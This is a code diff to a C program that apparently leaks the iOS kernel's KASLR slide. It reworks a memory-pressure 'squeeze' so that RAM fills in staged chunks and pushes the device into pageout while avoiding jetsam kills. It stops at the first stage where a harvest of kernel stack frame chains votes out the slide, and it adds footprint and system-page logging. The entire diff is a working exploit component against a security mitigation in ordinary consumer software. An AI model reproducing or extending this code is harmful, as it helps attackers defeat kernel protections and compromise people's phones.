@@ -482,12 +482,25 @@ static double kstack_park(int n)
  * there. An app cannot read the free count, but it can read its own headroom
  * before jetsam; filling to just under that limit is what pushes the device
  * into the pageout scan, since iOS already keeps little memory free.
- * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
+ * squeeze_hold() runs every groom tick and keeps the hold at that edge.
+ *
+ * That edge is the last stage, not the first. An app limit can be most of RAM
+ * (6529 MB of 7655 MB on an iPhone16,2 signed with the increased memory limit),
+ * and filling to it at once leaves the system about 1.5 GB, 1.1 GB of them
+ * wired: the kernel kills 29 daemons for vm-pageshortage, and the app does not
+ * survive it (JetsamEvent of 2026-12-27 11:20:51 +0300). So the hold is raised
+ * in stages a fifth of RAM apart, each for one stack tick, and stops at the
+ * first that discloses the slide; SQ_SYSTEM_RESERVE stays with the system. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN (384ull << 20)
+#define SQ_SYSTEM_RESERVE (2304ull << 20)
+#define SQ_FILL_PAUSE_US (20 * 1000)  /* between the chunks of the first stage */
+#define SQ_STAGE_SECONDS 6.0          /* a stack tick, and the harvest after it */
 static void **sq;
 static volatile int sq_n;
-static int sq_cap;
+static int sq_cap;    /* the current stage; squeeze_hold() fills up to it */
+static int sq_step;   /* chunks per stage */
+static int sq_full;   /* the last stage */
 static volatile int sustain_stop;
 static pthread_t sustain_tid;
 static int sustain_live;
@@ -526,23 +539,99 @@ static void sq_fill(uint64_t *p, uint64_t x)
 		memcpy(p + o, p, 1u << 20);
 }
 
+/* The footprint jetsam compares against the limit. Returns 0 if unreadable. */
+static uint64_t task_footprint(void)
+{
+	task_vm_info_data_t vmi;
+	mach_msg_type_number_t count = TASK_VM_INFO_COUNT;
+	if (task_info(mach_task_self(), TASK_VM_INFO, (task_info_t)&vmi, &count)
+	    != KERN_SUCCESS)
+		return 0;
+	return vmi.phys_footprint;
+}
+
+/* System-wide page counts for the log. Fails under a sandbox that refuses
+ * host_statistics(); callers print n/a then. */
+static int host_pages(vm_statistics64_data_t *v)
+{
+	mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
+	return host_statistics64(mach_host_self(), HOST_VM_INFO64,
+	                         (host_info64_t)v, &count) == KERN_SUCCESS;
+}
+
+/* The groom's exit condition, with the harvest's counts for the log. */
+static int harvest_state(uint32_t *v1, uint32_t *v2, uint64_t *pages, uint64_t *chains);
+
+/* Appends the system's page counts to the log line being written. */
+static void print_system_pages(void)
+{
+	vm_statistics64_data_t v;
+	if (!host_pages(&v)) {
+		printf("; system n/a\n");
+		return;
+	}
+	printf("; system free %llu MB, wired %llu MB, compressor %llu MB, pageouts %llu\n",
+	       (unsigned long long)(((uint64_t)v.free_count * KPAGE) >> 20),
+	       (unsigned long long)(((uint64_t)v.wire_count * KPAGE) >> 20),
+	       (unsigned long long)(((uint64_t)v.compressor_page_count * KPAGE) >> 20),
+	       (unsigned long long)v.pageouts);
+}
+
 /* Returns the MB held. */
 static size_t squeeze(void)
 {
 	size_t avail = os_proc_available_memory();
 	if (!avail)
 		return 0;
-	sq_cap = (int)(avail / SQ_CHUNK) + 1;
-	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
+	uint64_t mem = 0;
+	size_t ml = sizeof mem;
+	sysctlbyname("hw.memsize", &mem, &ml, NULL, 0);
+	/* The last stage is the app's edge, or RAM less the system's share if
+	 * that comes first. */
+	sq_full = (int)(avail / SQ_CHUNK) + 1;
+	if (mem > SQ_SYSTEM_RESERVE + SQ_CHUNK) {
+		int by_ram = (int)((mem - SQ_SYSTEM_RESERVE) / SQ_CHUNK);
+		if (by_ram < sq_full)
+			sq_full = by_ram;
+	}
+	sq_step = mem / 5 / SQ_CHUNK > 0 ? (int)(mem / 5 / SQ_CHUNK) : sq_full;
+	if (sq_step > sq_full)
+		sq_step = sq_full;
+	sq_cap = sq_step;
+	if (!(sq = calloc((size_t)sq_full, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
+	/* The limit, from the headroom and the footprint read together. The
+	 * headroom is an approximation that can lag a burst of allocations; the
+	 * footprint is exact, so it stops the fill if the two disagree. */
+	uint64_t limit = task_footprint() + avail;
 	while (sq_n < sq_cap && os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
+		if (limit && task_footprint() + SQ_APP_MARGIN / 2 > limit)
+			break;
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p == MAP_FAILED)
 			break;
 		sq_fill(p, x ^ (uint64_t)sq_n << 32);
 		sq[sq_n++] = p;
+		/* The harvest votes from its own thread all the while, and more
+		 * hold only risks the app: stop at the first decisive vote. */
+		uint32_t v1, v2;
+		uint64_t pages, chains;
+		int passed = harvest_state(&v1, &v2, &pages, &chains);
+		if (passed || (sq_n & 15) == 0) {
+			printf("[*] squeeze: %d MB held, %zu MB left; %llu pages, %llu with a "
+			       "frame chain, %u votes to %u",
+			       (int)(sq_n * (SQ_CHUNK >> 20)), os_proc_available_memory() >> 20,
+			       (unsigned long long)pages, (unsigned long long)chains,
+			       v1, v2);
+			print_system_pages();
+		}
+		if (passed)
+			break;
+		/* A burst of several GB gives pageout no time to reclaim before
+		 * the page shortage kills start. */
+		usleep(SQ_FILL_PAUSE_US);
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
@@ -641,6 +730,17 @@ static void vote_top(uint32_t *best, uint32_t *v1, uint32_t *v2)
 	*best = b;
 	*v1 = a;
 	*v2 = c;
+}
+
+static int harvest_state(uint32_t *v1, uint32_t *v2, uint64_t *pages, uint64_t *chains)
+{
+	uint32_t best;
+	pthread_mutex_lock(&g_lock);
+	vote_top(&best, v1, v2);
+	*pages = g_pages;
+	*chains = g_chainpages;
+	pthread_mutex_unlock(&g_lock);
+	return *v1 >= MIN_VOTES && *v1 >= 2 * *v2;
 }
 
 /* Find the longest frame-record chain in one kernel page and vote with each
@@ -827,6 +927,8 @@ static int kslide_main(int argc, char **argv)
 	double last = t0, elapsed = 0;
 	uint32_t best = 0, v1 = 0, v2 = 0;
 	int fired = 0;
+	double stage_at = 0;
+	int at_stage = 0;
 	while (!fired && g_stop != 2 && elapsed < budget) {
 		/* The load average and the stack tick are recomputed together
 		 * every 5 s, so a change in it marks a tick. With no load
@@ -857,6 +959,21 @@ static int kslide_main(int argc, char **argv)
 				park_grow(park_n);
 				kstack_park(park_n);
 				g_parks++;
+			}
+		}
+		/* A stage stays for one tick and the harvest after it; one that drew
+		 * no slide is not enough pressure, and the next is taken. */
+		if (sq_cap < sq_full && sq_n >= sq_cap) {
+			if (!at_stage) {
+				at_stage = 1;
+				stage_at = now();
+			} else if (now() - stage_at >= SQ_STAGE_SECONDS) {
+				at_stage = 0;
+				sq_cap = sq_cap + sq_step < sq_full ? sq_cap + sq_step : sq_full;
+				printf("[*] groom: %.1fs, no slide at %d MB held; raising the hold "
+				       "to %d MB\n", now() - t0,
+				       (int)(sq_n * (SQ_CHUNK >> 20)),
+				       (int)(sq_cap * (SQ_CHUNK >> 20)));
 			}
 		}
 		squeeze_hold();
